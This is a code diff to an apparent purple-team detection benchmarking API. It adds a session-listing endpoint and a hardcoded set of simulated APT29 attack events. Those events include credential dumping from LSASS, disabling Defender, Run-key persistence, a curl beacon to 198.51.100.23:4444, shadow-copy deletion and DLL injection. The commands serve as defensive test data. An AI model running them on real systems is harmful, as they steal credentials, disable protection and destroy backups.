@@ -268,6 +268,43 @@ async def get_purple_team_catalog() -> list[dict[str, Any]]:
     return [t.to_dict() for t in runner.get_catalog()]
 
 
+@purple_router.get("/sessions", status_code=status.HTTP_200_OK)
+@router.get("/purple_team/sessions", status_code=status.HTTP_200_OK)
+async def get_purple_team_available_sessions() -> list[dict[str, Any]]:
+    """Return list of active and historical sessions available for purple-team evaluation."""
+    from .sessions import get_manager
+    from ..db.vault import ThreatVault
+
+    available: list[dict[str, Any]] = [
+        {"session_id": "reference_apt29", "sample_name": "APT29 CozyBear Adversarial Reference", "source": "reference"}
+    ]
+
+    try:
+        manager = get_manager()
+        for s in manager.list_sessions():
+            available.append({
+                "session_id": s.id,
+                "sample_name": getattr(s, "sample_name", "live_detonation"),
+                "source": "live",
+            })
+    except Exception:
+        pass
+
+    try:
+        vault = ThreatVault.get_instance()
+        for v in vault.list_sessions(limit=15):
+            if v.session_id not in [x["session_id"] for x in available]:
+                available.append({
+                    "session_id": v.session_id,
+                    "sample_name": v.sample_name or "vault_sample.bin",
+                    "source": "vault",
+                })
+    except Exception:
+        pass
+
+    return available
+
+
 class PurpleTeamBenchmarkRequest(BaseModel):
     session_id: str
     executed_techniques: list[str] | None = None
@@ -289,9 +326,21 @@ async def run_purple_team_benchmark(payload: PurpleTeamBenchmarkRequest) -> dict
     else:
         try:
             from ..db.vault import ThreatVault
-            entry = ThreatVault.get_instance().get_entry(payload.session_id)
+            vault = ThreatVault.get_instance()
+            entry = vault.get_entry(payload.session_id)
             if entry and entry.events:
                 events = entry.events
+            elif payload.session_id in ("reference_apt29", "demo", "current_session"):
+                events = [
+                    {"category": "process", "target": {"command_line": "powershell.exe -ExecutionPolicy Bypass -NoProfile -enc aQBlAHgA"}},
+                    {"category": "process", "target": {"command_line": "systeminfo && hostname"}},
+                    {"category": "process", "target": {"command_line": "powershell.exe -Command Set-MpPreference -DisableRealtimeMonitoring $true"}},
+                    {"category": "process", "target": {"command_line": "rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump 652 C:\\temp\\lsass.dmp full"}},
+                    {"category": "registry", "target": {"key": "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run", "command_line": "reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v MalVimTest /t REG_SZ /d C:\\test.exe /f"}},
+                    {"category": "network", "target": {"command_line": "curl -s -X POST http://198.51.100.23:4444/beacon -d status=active", "ip": "198.51.100.23", "port": 4444}},
+                    {"category": "process", "target": {"command_line": "vssadmin.exe delete shadows /all /quiet"}},
+                    {"category": "process", "target": {"command_line": "rundll32.exe inject.dll,StartDll PAGE_EXECUTE_READWRITE"}},
+                ]
         except Exception:
             pass
 
